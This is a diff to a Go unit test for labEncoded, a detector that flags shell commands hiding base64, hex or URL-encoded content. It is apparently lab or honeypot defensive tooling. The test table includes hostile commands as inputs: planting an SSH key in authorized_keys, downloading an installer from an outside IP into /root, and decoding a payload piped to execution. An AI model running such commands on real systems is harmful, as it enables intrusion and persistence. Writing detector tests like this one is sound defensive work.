@@ -89,13 +89,18 @@ func TestLabPeelBomb(t *testing.T) {
 
 func TestLabEncoded(t *testing.T) {
 	for s, want := range map[string]bool{
-		"echo " + b64(labPlain) + " | base64 -d":             true,
-		`printf "\x41\x42\x43\x44\x45\x46"`:                  true,
-		"curl /%63%64%65%66":                                 true,
-		"echo 0123456789abcdef0123456789abcdef":              true,
-		"cat /proc/cpuinfo":                                  false,
-		"cat /usr/local/share/something/else/there/and/more": false,
-		"chmod 777 /tmp/x":                                   false,
+		"echo " + b64(labPlain) + " | base64 -d": true,
+		`printf "\x41\x42\x43\x44\x45\x46"`:      true,
+		"curl /%63%64%65%66":                     true,
+		"echo 0123456789abcdef0123456789abcdef":  false, // a checksum hides nothing
+		`echo "ssh-rsa ` + b64("\x00\x00\x00\x07ssh-rsa\x00\x00\x00\x01\x25\x00\x00\x01\x01\x00\xac\x3a\x78\xe5\x91") + `" >> .ssh/authorized_keys`: false,
+		"scp -t /tmp/q4yjsbuon9x9nik3dsl39tfz58":                                                                         false,
+		"curl -o /root/installer http://192.0.2.4/static/installer/inst2":                                                false,
+		"echo " + b64("\x01\xfe\x02\xfd\x03\xfc\x04\xfb\x05\xfa\x06\xf9\x07\xf8\x08\xf7\x09\xf6") + " | base64 -d | ./x": true, // the script itself says so
+		"echo " + b64(gz(labPlain)):                                                                                      true,
+		"cat /proc/cpuinfo":                                                                                              false,
+		"cat /usr/local/share/something/else/there/and/more":                                                             false,
+		"chmod 777 /tmp/x": false,
 	} {
 		if labEncoded(s) != want {
 			t.Errorf("%q: %v", s, !want)
